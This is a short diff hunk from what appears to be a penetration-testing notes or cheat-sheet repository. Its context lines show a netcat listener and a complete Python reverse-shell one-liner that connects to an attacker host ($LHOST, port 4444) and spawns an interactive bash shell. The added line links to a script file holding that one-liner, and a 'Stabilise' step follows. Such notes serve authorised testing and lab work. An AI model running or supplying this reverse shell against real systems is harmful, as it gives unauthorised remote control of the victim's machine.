@@ -169,6 +169,8 @@ nc -lvnp 4444
 import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("$LHOST",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/bash","-i"])
 ```
 
+The recorded one-liner is stored as [python-reverse-shell-oneliner.py](../../../scripts/reverse-shells/python-reverse-shell-oneliner.py).
+
 Stabilise:
 ```bash
 # What it does: execute a script or program with the specified arguments.
